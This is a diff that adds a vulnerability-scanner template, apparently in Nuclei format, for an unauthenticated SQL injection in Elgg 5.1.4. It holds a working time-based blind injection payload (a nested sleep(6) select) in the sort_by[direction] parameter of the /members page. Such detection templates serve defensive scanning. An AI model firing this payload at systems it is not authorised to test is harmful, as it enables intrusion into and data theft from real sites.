@@ -1,0 +1,46 @@
+id: elgg-sqli
+name: Elgg 5.1.4 - SQL Injection
+author: s4e-io
+severity: high
+description: Elgg 5.1.4 version has a SQL Injection vulnerability in the sort_by[direction] parameter. This vulnerability allows an unauthenticated attacker to manipulate SQL queries by injecting malicious SQL code, potentially leading to unauthorized data access or database compromise. No user authentication is required to exploit this vulnerability.
+tags:
+- elgg
+- sqli
+- vuln
+- nuclei
+references:
+- https://github.com/4rdr/proofs/blob/main/info/Elgg_unauth_SQLi_5.1.4.md
+- https://github.com/Elgg/Elgg
+info:
+  cwe-id: CWE-89
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- raw:
+  - 'GET / HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+- raw:
+  - 'GET /members?sort_by%5Bproperty%5D=name&sort_by%5Bproperty_type%5D=metadata&sort_by%5Bdirection%5D=desc%2c(select*from(select(sleep(6)))a) HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - duration >= 6
+    - contains(body,"All members")
+    - status_code == 200
+  - type: dsl
+    condition: and
+    dsl:
+    - (contains(body_1, "elgg.js") && (status_code_1 == 200))
